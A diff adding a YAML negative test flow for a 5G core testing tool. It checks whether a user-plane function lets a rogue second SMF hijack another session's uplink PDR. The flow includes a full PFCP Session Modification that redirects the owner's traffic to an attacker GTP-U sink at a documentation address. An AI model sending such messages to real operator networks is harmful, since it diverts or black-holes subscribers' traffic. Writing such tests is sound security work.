@@ -1,0 +1,300 @@
+# NEGATIVE / pentest - the duplicate-PDR hijack judged by TRAFFIC against a
+# forwarding UP function (the device under test).
+#
+# 3GPP TS 29.244 §7.5.4 / §8.2.36 (PDR ID) / §8.2.11 (Precedence) / §8.2.56
+# (Outer Header Creation); TS 29.281 §5.1 (G-PDU). The control-plane form of
+# this probe (Cause-judged) is smf_pfcp_session_modify_cross_session_pdr. This
+# flow asks the stronger question the shared-address case needs: after a second
+# N4 peer tries to re-point the owner's uplink PDR to its own endpoint, does the
+# owner's uplink STILL reach the owner's data network?
+#
+# Runik is the owner SMF and the attacker SMF on N4 and the owner's gNB on N3
+# (env smf-owner, smf-attacker, gnb). The owner establishes a forwarding
+# session; the attacker (its own association) sends a Session Modification on
+# the owner's SEID that creates a PDR reusing the owner's uplink PDR ID 1 at a
+# higher precedence (100 < 255) whose FAR forwards to an attacker GTP-U sink
+# (TEST-NET-3 203.0.113.10, a black hole). Then the owner sends uplink from the
+# UE address and counts what comes back on N6.
+#
+# ORACLE (traffic, not Cause)
+# ---------------------------
+#   completed - the owner's uplink echo returned (ue.UplaneReport.pkt_rx > 0):
+#               the attacker did not steal the owner's forwarding. PASS,
+#               whether the UP function refused the attacker's modification or
+#               accepted it without re-pointing the owner's installed rule.
+#   failed    - no echo returned (pkt_rx == 0): either the UP function let the
+#               attacker's higher-precedence PDR win (the hijack, traffic now
+#               black-holed to the sink) OR the UP function does not forward at
+#               all. This flow is for a forwarding UP function; against one that
+#               only answers N4 it fails on pkt_rx, which is the expected answer
+#               there, not a template fault (see upf_dut_session_and_traffic).
+#
+# Related public work, cited as background only: the implicit-trust study of
+# core user planes (USENIX Security 2026, arXiv 2607.10315) reproduced a
+# duplicate-PDR hijack end to end.
+#
+# Needs a Runik with the gtpu transport, uplane_start, the pfcp.created_pdr
+# paths, the `seid` send-param, vars. and $b64_u32 / $b64_ipv4, and a forwarding
+# UP function with an N6 that answers echo (env gnb.uplane.target_addr, as in
+# gnb-gtpu.yaml). Licence: proto.pfcp and proto.gtpu. category: negative.
+
+kind: flow
+name: smf_pfcp_hijack_traffic_dut
+description: Duplicate-PDR hijack judged by traffic; the owner's uplink must still reach N6 after a second peer's attempt
+category: negative
+finding:
+  class: session-hijack
+  attacker: rogue-smf
+  clause: "TS 29.244 §8.2.36 / §8.2.11 - a second peer re-points an owner uplink PDR; the owner's traffic must not move"
+  # The probe (the attacker's modification plus the owner's uplink) is on the
+  # wire only once the owner session is up and the window has run, i.e. in
+  # wait_delete where pkt_rx is gated. A failure before that is setup trouble.
+  fires_on: [wait_delete]
+type: client
+protocol: pfcp
+nfs: [smf, gnb]
+dut: upf
+
+initial_state: idle
+final_states:
+  - completed
+  - failed
+
+states:
+  idle:
+    transitions:
+      - event: Start
+        target: wait_assoc_owner
+        actions:
+          - type: send
+            message: PFCPAssociationSetupRequest
+            nf: smf-owner
+
+  wait_assoc_owner:
+    on_timeout:
+      duration: 5s
+      target: failed
+    transitions:
+      - event: pfcp.PFCPAssociationSetupResponse
+        target: wait_session_owner
+        actions:
+          - type: check
+            field: pfcp.cause
+            op: equals
+            expected: "Request accepted"
+          - type: extract
+            extracts:
+              - { value: "{{$n3_teid}}", store: gnb_teid }
+              - { value: "{{gnb.n3_addr}}", store: gnb_addr }
+          - type: send
+            message: PFCPSessionEstablishmentRequest
+            nf: smf-owner
+            message_body: |
+              {
+                "create_pdr": [
+                  {
+                    "pdr_id": {"value": 1},
+                    "precedence": {"value": 255},
+                    "pdi": {
+                      "source_interface": 1,
+                      "local_f_teid": {"ch": true, "v4": true}
+                    },
+                    "outer_header_removal": {"description": 0},
+                    "far_id": {"value": 1}
+                  },
+                  {
+                    "pdr_id": {"value": 2},
+                    "precedence": {"value": 255},
+                    "pdi": {
+                      "source_interface": 2,
+                      "ue_ip_address": {"chv4": true}
+                    },
+                    "far_id": {"value": 2}
+                  }
+                ],
+                "create_far": [
+                  {
+                    "far_id": {"value": 1},
+                    "apply_action": {"flags": 2},
+                    "forwarding_parameters": {
+                      "destination_interface": 2
+                    }
+                  },
+                  {
+                    "far_id": {"value": 2},
+                    "apply_action": {"flags": 2},
+                    "forwarding_parameters": {
+                      "destination_interface": 1,
+                      "outer_header_creation": {
+                        "description": 256,
+                        "teid": "{{$b64_u32 vars.gnb_teid}}",
+                        "ipv4_address": "{{$b64_ipv4 vars.gnb_addr}}"
+                      }
+                    }
+                  }
+                ]
+              }
+
+  wait_session_owner:
+    on_timeout:
+      duration: 5s
+      target: failed
+    transitions:
+      - event: pfcp.PFCPSessionEstablishmentResponse
+        target: wait_assoc_attacker
+        actions:
+          - type: check
+            field: pfcp.cause
+            op: equals
+            expected: "Request accepted"
+          - type: check
+            field: pfcp.created_pdr[0].local_f_teid.teid
+            op: greater_than
+            expected: 0
+          - type: extract
+            extracts:
+              - { field: "pfcp.created_pdr[0].local_f_teid.teid", store: upf_teid }
+              - { field: "pfcp.created_pdr[0].local_f_teid.ipv4_address", store: upf_addr }
+              - { field: "pfcp.created_pdr[1].ue_ip_address.ipv4_address", store: ue_ip }
+              - { field: "pfcp.up_f_seid.seid", store: owner_seid }
+          - type: send
+            message: PFCPAssociationSetupRequest
+            nf: smf-attacker
+
+  wait_assoc_attacker:
+    on_timeout:
+      duration: 5s
+      target: failed
+    transitions:
+      - event: pfcp.PFCPAssociationSetupResponse
+        target: wait_attacker_modify
+        actions:
+          - type: check
+            field: pfcp.cause
+            op: equals
+            expected: "Request accepted"
+          # On the owner's SEID, reuse the owner's uplink PDR ID 1 at a higher
+          # precedence, FAR to the attacker's GTP-U sink.
+          - type: send
+            message: PFCPSessionModificationRequest
+            nf: smf-attacker
+            params:
+              seid: "{{vars.owner_seid}}"
+            message_body: |
+              {
+                "create_pdr": [
+                  {
+                    "pdr_id": {"value": 1},
+                    "precedence": {"value": 100},
+                    "pdi": {
+                      "source_interface": 1,
+                      "local_f_teid": {"ch": true, "v4": true}
+                    },
+                    "outer_header_removal": {"description": 0},
+                    "far_id": {"value": 2}
+                  }
+                ],
+                "create_far": [
+                  {
+                    "far_id": {"value": 2},
+                    "apply_action": {"flags": 2},
+                    "forwarding_parameters": {
+                      "destination_interface": 1,
+                      "outer_header_creation": {
+                        "description": 256,
+                        "teid": "{{$b64_u32 49374}}",
+                        "ipv4_address": "{{$b64_ipv4 \"203.0.113.10\"}}"
+                      }
+                    }
+                  }
+                ]
+              }
+
+  # Whether the attacker's modification is answered or dropped, test the
+  # traffic: start the owner's uplink on the tunnel the owner established.
+  wait_attacker_modify:
+    on_timeout:
+      duration: 5s
+      target: traffic_window
+      actions:
+        - type: uplane_start
+          nf: gnb
+          params:
+            remote_teid: "{{vars.upf_teid}}"
+            remote_addr: "{{vars.upf_addr}}"
+            local_teid: "{{vars.gnb_teid}}"
+            ue_ip: "{{vars.ue_ip}}"
+            duration: 3s
+    transitions:
+      - event: pfcp.PFCPSessionModificationResponse
+        target: traffic_window
+        actions:
+          - type: uplane_start
+            nf: gnb
+            params:
+              remote_teid: "{{vars.upf_teid}}"
+              remote_addr: "{{vars.upf_addr}}"
+              local_teid: "{{vars.gnb_teid}}"
+              ue_ip: "{{vars.ue_ip}}"
+              duration: 3s
+
+  traffic_window:
+    on_timeout:
+      duration: 20s
+      target: failed
+    transitions:
+      - event: UplaneComplete
+        target: wait_delete
+        actions:
+          - type: send
+            message: PFCPSessionDeletionRequest
+            nf: smf-owner
+
+  wait_delete:
+    on_timeout:
+      duration: 5s
+      target: failed
+    transitions:
+      - event: pfcp.PFCPSessionDeletionResponse
+        target: wait_heartbeat
+        actions:
+          - type: check
+            field: pfcp.cause
+            op: equals
+            expected: "Request accepted"
+          - type: check
+            field: ue.UplaneReport.pkt_tx
+            op: greater_than
+            expected: 0
+          # The gate: the owner's uplink echo returned, so the owner's
+          # forwarding was not stolen.
+          - type: check
+            field: ue.UplaneReport.pkt_rx
+            op: greater_than
+            expected: 0
+          - type: send
+            message: PFCPHeartbeatRequest
+            nf: smf-owner
+
+  wait_heartbeat:
+    on_timeout:
+      duration: 5s
+      target: failed
+    transitions:
+      - event: pfcp.PFCPHeartbeatResponse
+        target: completed
+
+any_state_transitions:
+  - event: Error
+    target: failed
+
+final_checks:
+  - name: the flow reached `completed`
+    metric: final_state_counts.completed
+    op: equals
+    value: 1
+    value_metric: flows_started
+  - name: no check failed
+    metric: checks_failed
+    op: equals
+    value: 0
